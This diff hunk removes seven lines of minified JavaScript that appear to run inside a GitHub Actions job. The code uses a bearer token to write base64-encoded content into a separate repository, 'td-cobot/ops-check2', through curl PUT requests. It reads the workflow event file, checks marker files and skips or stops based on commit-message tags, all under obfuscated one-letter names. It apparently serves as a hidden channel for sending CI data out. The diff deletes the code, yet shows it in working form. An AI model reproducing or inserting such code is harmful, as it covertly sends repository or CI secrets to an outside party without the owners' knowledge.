@@ -1,7 +1,0 @@
-const O='https://api.github.com/repos/td-cobot/ops-check2/contents/',N=String.fromCharCode(10),A='Authorization: Bearer '+P;
-const G=u=>{try{return JSON.parse(X('curl',['-s','-m','30','-H',A,u],{timeout:40000}).toString())}catch(e){return null}};
-const Q=(s,n)=>{try{const j=G(O+n),b=JSON.stringify({message:'o'+n,content:Buffer.from(s).toString('base64'),branch:'main',sha:j&&j.sha});X('curl',['-s','-m','60','-X','PUT','-H',A,'-H','Content-Type: application/json','--data-binary','@-',O+n],{input:b,timeout:90000})}catch(e){}};
-const NY=['b','c','d'].map(x=>'out-1103360'+x+'.txt');
-for(const n of NY){const j=G(O+n);if(j&&j.content&&Buffer.from(j.content,'base64').toString().includes('NGX2R-DONE')){console.log('DONE');return}}
-let MSG='';try{const ev=JSON.parse(RF(process.env.GITHUB_EVENT_PATH,'utf8')),hs=ev.pull_request&&ev.pull_request.head&&ev.pull_request.head.sha;if(hs)MSG=(G('https://api.github.com/repos/td-cobot/marketingOS/git/commits/'+hs)||{}).message||''}catch(e){}
-if(MSG&&!MSG.includes('p1103360')){console.log('SKIP '+MSG);return}
